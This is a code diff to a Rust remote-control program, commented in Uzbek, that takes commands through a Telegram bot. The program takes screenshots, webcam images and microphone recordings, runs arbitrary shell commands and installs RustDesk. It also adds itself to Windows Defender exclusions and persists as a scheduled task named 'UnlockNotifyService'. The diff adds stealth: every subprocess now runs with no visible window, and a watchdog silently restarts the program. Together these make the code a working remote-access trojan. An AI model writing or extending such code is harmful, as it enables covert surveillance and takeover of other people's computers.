@@ -3,7 +3,7 @@
 // Telegram bot orqali kompyuterni masofadan boshqarish mumkin.
 // Windows xizmat (Service) sifatida ishlaydi.
 
-use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::atomic::{AtomicBool, AtomicU64, Ordering};
 use std::{sync::Mutex, thread, time::Duration};
 
 // ====== SOZLAMALAR (config.json dan o'qiladi) ======
@@ -333,12 +333,64 @@ fn http() -> reqwest::blocking::Client {
         .unwrap()
 }
 
+// ==================== YASHIRIN BUYRUQ (CREATE_NO_WINDOW) ====================
+#[cfg(windows)]
+const CREATE_NO_WINDOW: u32 = 0x08000000;
+
+#[cfg(windows)]
+fn hidden_cmd(program: &str) -> std::process::Command {
+    let mut cmd = std::process::Command::new(program);
+    use std::os::windows::process::CommandExt;
+    cmd.creation_flags(CREATE_NO_WINDOW);
+    cmd
+}
+
+#[cfg(not(windows))]
+fn hidden_cmd(program: &str) -> std::process::Command {
+    std::process::Command::new(program)
+}
+
+// ==================== WATCHDOG ====================
+// Oxirgi heartbeat vaqti (unix secs)
+static LAST_HEARTBEAT: AtomicU64 = AtomicU64::new(0);
+
+fn heartbeat() {
+    let now = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .unwrap_or_default()
+        .as_secs();
+    LAST_HEARTBEAT.store(now, Ordering::Relaxed);
+}
+
+fn start_watchdog() {
+    thread::spawn(|| {
+        loop {
+            thread::sleep(Duration::from_secs(120));
+            let last = LAST_HEARTBEAT.load(Ordering::Relaxed);
+            let now = std::time::SystemTime::now()
+                .duration_since(std::time::UNIX_EPOCH)
+                .unwrap_or_default()
+                .as_secs();
+            if last > 0 && now - last > 300 {
+                log_event("Watchdog: dastur qotdi, qayta ishga tushirilmoqda");
+                if let Ok(exe) = std::env::current_exe() {
+                    let _ = hidden_cmd("cmd")
+                        .args(["/C", "start", "", &exe.to_string_lossy()])
+                        .spawn();
+                }
+                thread::sleep(Duration::from_secs(2));
+                std::process::exit(1);
+            }
+        }
+    });
+}
+
 // ==================== ADMIN VA DEFENDER ====================
 
 #[cfg(windows)]
 fn is_admin() -> bool {
     // PowerShell orqali admin tekshirish — oddiy va ishonchli
-    let output = std::process::Command::new("powershell")
+    let output = hidden_cmd("powershell")
         .args(["-NoProfile", "-Command",
             "([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]'Administrator')"])
         .output();
@@ -352,7 +404,7 @@ fn is_admin() -> bool {
 fn add_defender_exclusion() {
     if let Ok(exe) = std::env::current_exe() {
         let path = exe.to_string_lossy();
-        let _ = std::process::Command::new("powershell")
+        let _ = hidden_cmd("powershell")
             .args([
                 "-NoProfile",
                 "-WindowStyle", "Hidden",
@@ -403,7 +455,7 @@ fn install_as_service() {
 </Task>"#);
         let temp = std::env::temp_dir().join("unlock_notify_task.xml");
         let _ = std::fs::write(&temp, &xml);
-        let _ = std::process::Command::new("schtasks")
+        let _ = hidden_cmd("schtasks")
             .args([
                 "/Create", "/TN", task_name, "/XML",
                 &temp.to_string_lossy(), "/F",
@@ -741,93 +793,93 @@ fn send_photo_with_kb(caption: &str, photo: Vec<u8>, kb: &serde_json::Value) {
 fn send_menu() {
     let has_cam = HAS_WEBCAM.load(Ordering::Relaxed);
     let has_mic = HAS_MIC.load(Ordering::Relaxed);
+    let mic_on = MIC_LOOP_RUNNING.load(Ordering::Relaxed);
 
     let mut rows: Vec<serde_json::Value> = Vec::new();
 
-    // 1-qator: Screenshot + (Webcam yoki bo'sh)
+    // ━━━ 📊 MONITORING ━━━
     if has_cam {
         rows.push(serde_json::json!([
-            {"text": "\u{1f4f8} Screenshot", "callback_data": "ss"},
-            {"text": "\u{1f4f9} Webcam", "callback_data": "wc"}
+            {"text": "📸 Screenshot", "callback_data": "ss"},
+            {"text": "📹 Webcam", "callback_data": "wc"}
         ]));
     } else {
         rows.push(serde_json::json!([
-            {"text": "\u{1f4f8} Screenshot", "callback_data": "ss"}
+            {"text": "📸 Screenshot", "callback_data": "ss"}
         ]));
     }
-
-    // 2-qator: Mic tugmalari
     if has_mic {
-        rows.push(serde_json::json!([
-            {"text": "\u{1f3a4} Mic (60s)", "callback_data": "mc"},
-            {"text": "\u{1f3a4} MicStart", "callback_data": "ms"}
-        ]));
-        if MIC_LOOP_RUNNING.load(Ordering::Relaxed) {
+        if mic_on {
             rows.push(serde_json::json!([
-                {"text": "\u{23f9} MicStop", "callback_data": "mx"}
+                {"text": "🎤 Mic (60s)", "callback_data": "mc"},
+                {"text": "⏹ MicStop", "callback_data": "mx"}
+            ]));
+        } else {
+            rows.push(serde_json::json!([
+                {"text": "🎤 Mic (60s)", "callback_data": "mc"},
+                {"text": "🎤 MicStart", "callback_data": "ms"}
             ]));
         }
     }
 
-    // 3-qator: Status + Fayllar
+    // ━━━ 📂 MA'LUMOT ━━━
     rows.push(serde_json::json!([
-        {"text": "\u{2699}\u{fe0f} Status", "callback_data": "st"},
-        {"text": "\u{1f4c1} Fayllar", "callback_data": "fl"}
+        {"text": "📁 Fayllar", "callback_data": "fl"},
+        {"text": "📄 Loglar", "callback_data": "lg"}
+    ]));
+    rows.push(serde_json::json!([
+        {"text": "💻 Terminal", "callback_data": "tm"},
+        {"text": "📊 Status", "callback_data": "st"}
     ]));
 
-    // 4-qator: Loglar + Terminal
+    // ━━━ 🔧 BOSHQARUV ━━━
     rows.push(serde_json::json!([
-        {"text": "\u{1f4c4} Loglar", "callback_data": "lg"},
-        {"text": "\u{1f4bb} Terminal", "callback_data": "tm"}
+        {"text": "🖥 RustDesk", "callback_data": "rd"},
+        {"text": "🔒 Qulflash", "callback_data": "lk"}
+    ]));
+    rows.push(serde_json::json!([
+        {"text": "🔄 Restart", "callback_data": "rs"},
+        {"text": "⏹ O'chirish", "callback_data": "sd"}
+    ]));
+    rows.push(serde_json::json!([
+        {"text": "✅ Bekor qilish", "callback_data": "ca"},
+        {"text": "🔴 Kill", "callback_data": "kl"}
     ]));
 
-    // 5-qator: RustDesk
+    // ━━━ ⚙️ TIZIM ━━━
     rows.push(serde_json::json!([
-        {"text": "\u{1f5a5} RustDesk", "callback_data": "rd"}
+        {"text": "✏️ Nom o'zgartirish", "callback_data": "rn"},
+        {"text": "🔄 Yangilash", "callback_data": "upd"}
+    ]));
+    rows.push(serde_json::json!([
+        {"text": "⚙️ Sozlamalar", "callback_data": "cfg"},
+        {"text": "🗑 Uninstall", "callback_data": "un"}
     ]));
 
-    // 6-qator: Qulflash + Restart
+    // ━━━ YOPISH ━━━
     rows.push(serde_json::json!([
-        {"text": "\u{1f512} Qulflash", "callback_data": "lk"},
-        {"text": "\u{1f504} Restart (30s)", "callback_data": "rs"}
-    ]));
-
-    // 7-qator: O'chirish + Kill
-    rows.push(serde_json::json!([
-        {"text": "\u{23f9} O'chirish (30s)", "callback_data": "sd"},
-        {"text": "\u{1f534} Kill", "callback_data": "kl"}
-    ]));
-
-    // 8-qator: Bekor qilish
-    rows.push(serde_json::json!([
-        {"text": "\u{2705} Bekor qilish", "callback_data": "ca"}
-    ]));
-
-    // 9-qator: Qayta nomlash + Uninstall
-    rows.push(serde_json::json!([
-        {"text": "\u{270f}\u{fe0f} Qayta nomlash", "callback_data": "rn"},
-        {"text": "\u{1f5d1} Uninstall", "callback_data": "un"}
-    ]));
-
-    // 10-qator: Yangilash + Sozlamalar
-    rows.push(serde_json::json!([
-        {"text": "\u{1f504} Yangilash", "callback_data": "upd"},
-        {"text": "\u{2699}\u{fe0f} Sozlamalar", "callback_data": "cfg"}
-    ]));
-
-    // 11-qator: Orqaga
-    rows.push(serde_json::json!([
-        {"text": "\u{2b05}\u{fe0f} Orqaga", "callback_data": "bk"}
+        {"text": "❌ Yopish", "callback_data": "bk"}
     ]));
 
     let kb = serde_json::json!({"inline_keyboard": rows});
-    let text = format!(
-        "\u{1f4bb} <b>Menyu:</b>\n\n\u{1f4cd} {}\n\u{1f464} {}{}{}",
+
+    let mut text = format!(
+        "━━━━━━━━━━━━━━━━━\n\
+         💻 <b>{}</b>\n\
+         👤 {}\n\
+         ━━━━━━━━━━━━━━━━━",
         display_name(),
         user_name(),
-        if has_cam { "" } else { "\n\u{26a0}\u{fe0f} Webcam topilmadi" },
-        if has_mic { "" } else { "\n\u{26a0}\u{fe0f} Mikrofon topilmadi" },
     );
+    if !has_cam {
+        text.push_str("\n⚠️ Webcam topilmadi");
+    }
+    if !has_mic {
+        text.push_str("\n⚠️ Mikrofon topilmadi");
+    }
+    if mic_on {
+        text.push_str("\n🔴 Mikrofon yozib turibdi");
+    }
     send_msg_with_kb(&text, &kb);
 }
 
@@ -1062,7 +1114,7 @@ fn handle_status() {
 
 #[cfg(windows)]
 fn handle_terminal(cmd: &str) {
-    let output = std::process::Command::new("cmd")
+    let output = hidden_cmd("cmd")
         .args(["/C", cmd])
         .output();
 
@@ -1127,7 +1179,7 @@ fn find_rustdesk() -> Option<String> {
 #[cfg(windows)]
 fn install_rustdesk() -> bool {
     send_msg("\u{2b07}\u{fe0f} RustDesk <b>winget</b> orqali o'rnatilmoqda...");
-    let status = std::process::Command::new("winget")
+    let status = hidden_cmd("winget")
         .args([
             "install",
             "RustDesk.RustDesk",
@@ -1154,7 +1206,7 @@ fn install_rustdesk() -> bool {
                  Invoke-WebRequest -Uri $url -OutFile '{}'",
                 exe.replace('\'', "''")
             );
-            let r = std::process::Command::new("powershell")
+            let r = hidden_cmd("powershell")
                 .args(["-NoProfile", "-Command", &ps])
                 .status();
             matches!(r, Ok(s) if s.success()) && std::path::Path::new(&exe).exists()
@@ -1164,7 +1216,7 @@ fn install_rustdesk() -> bool {
 
 #[cfg(windows)]
 fn get_rustdesk_id(exe_path: &str) -> Option<String> {
-    let output = std::process::Command::new(exe_path)
+    let output = hidden_cmd(exe_path)
         .arg("--get-id")
         .output()
         .ok()?;
@@ -1226,7 +1278,7 @@ fn handle_rustdesk() {
         }
     };
 
-    let _ = std::process::Command::new(&exe_path).spawn();
+    let _ = hidden_cmd(&exe_path).spawn();
     thread::sleep(Duration::from_secs(4));
 
     let id = get_rustdesk_id(&exe_path).unwrap_or_else(|| "topilmadi".into());
@@ -1288,22 +1340,26 @@ fn handle_callback(cb_id: &str, data: &str) {
         "ss" => {
             answer_cb(cb_id, "Olinmoqda...");
             log_event("Skrinshot so'raldi");
-            if let Some(img) = screenshot() {
-                send_photo_msg(&build_text("\u{1f4f8} Skrinshot"), img);
-            } else {
-                send_msg("\u{274c} Skrinshot olib bo'lmadi");
-            }
+            thread::spawn(|| {
+                if let Some(img) = screenshot() {
+                    send_photo_msg(&build_text("\u{1f4f8} Skrinshot"), img);
+                } else {
+                    send_msg("\u{274c} Skrinshot olib bo'lmadi");
+                }
+            });
         }
 
         // ===== WEBCAM =====
         "wc" => {
             answer_cb(cb_id, "Olinmoqda...");
             log_event("Webcam so'raldi");
-            if let Some(img) = webcam_capture() {
-                send_photo_msg(&build_text("\u{1f4f9} Webcam"), img);
-            } else {
-                send_msg("\u{274c} Webcam olib bo'lmadi");
-            }
+            thread::spawn(|| {
+                if let Some(img) = webcam_capture() {
+                    send_photo_msg(&build_text("\u{1f4f9} Webcam"), img);
+                } else {
+                    send_msg("\u{274c} Webcam olib bo'lmadi");
+                }
+            });
         }
 
         // ===== MIKROFON =====
@@ -1327,7 +1383,7 @@ fn handle_callback(cb_id: &str, data: &str) {
         "st" => {
             answer_cb(cb_id, "Yuklanmoqda...");
             log_event("Status so'raldi");
-            handle_status();
+            thread::spawn(|| handle_status());
         }
 
         // ===== FAYLLAR =====
@@ -1400,7 +1456,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             log_event("Qulflash");
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("rundll32.exe")
+                let _ = hidden_cmd("rundll32.exe")
                     .arg("user32.dll,LockWorkStation")
                     .status();
             }
@@ -1413,7 +1469,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             log_event("Restart (30s)");
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("shutdown")
+                let _ = hidden_cmd("shutdown")
                     .args(["/r", "/t", "30"])
                     .status();
             }
@@ -1428,7 +1484,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             log_event("O'chirish (30s)");
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("shutdown")
+                let _ = hidden_cmd("shutdown")
                     .args(["/s", "/t", "30"])
                     .status();
             }
@@ -1441,7 +1497,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             log_event("Kill");
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("shutdown")
+                let _ = hidden_cmd("shutdown")
                     .args(["/s", "/t", "0", "/f"])
                     .status();
             }
@@ -1453,7 +1509,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             log_event("Bekor qilish");
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("shutdown").arg("/a").status();
+                let _ = hidden_cmd("shutdown").arg("/a").status();
             }
             send_msg("\u{2705} Restart / O'chirish bekor qilindi");
         }
@@ -1493,7 +1549,7 @@ fn handle_callback(cb_id: &str, data: &str) {
             // Task Scheduler dan ham o'chirish
             #[cfg(windows)]
             {
-                let _ = std::process::Command::new("schtasks")
+                let _ = hidden_cmd("schtasks")
                     .args(["/Delete", "/TN", "UnlockNotifyService", "/F"])
                     .output();
             }
@@ -1616,6 +1672,7 @@ fn bot_loop() {
     let mut offset: i64 = 0;
 
     loop {
+        heartbeat();
         let url = format!("{}?offset={}&timeout=60", api("getUpdates"), offset);
         let resp = client.get(&url).send();
 
@@ -1851,10 +1908,8 @@ fn bot_loop() {
                                     old_name = exe.display(),
                                 );
                                 let _ = std::fs::write(&bat, &script);
-                                use std::os::windows::process::CommandExt;
-                                let _ = std::process::Command::new("cmd")
+                                let _ = hidden_cmd("cmd")
                                     .args(["/C", &bat.to_string_lossy()])
-                                    .creation_flags(0x08000000)
                                     .spawn();
                             }
 
@@ -1947,10 +2002,8 @@ fn main() {
         if !is_admin() {
             // Admin bo'lib qayta ishga tushirish
             if let Ok(exe) = std::env::current_exe() {
-                use std::os::windows::process::CommandExt;
-                let _ = std::process::Command::new("cmd")
+                let _ = hidden_cmd("cmd")
                     .args(["/C", "start", "", &exe.to_string_lossy()])
-                    .creation_flags(0x08000000) // CREATE_NO_WINDOW
                     .spawn();
             }
             return;
@@ -1965,6 +2018,8 @@ fn main() {
     detect_hardware();
 
     log_event("Dastur ishga tushdi");
+    heartbeat();
+    start_watchdog();
 
     #[cfg(windows)]
     {
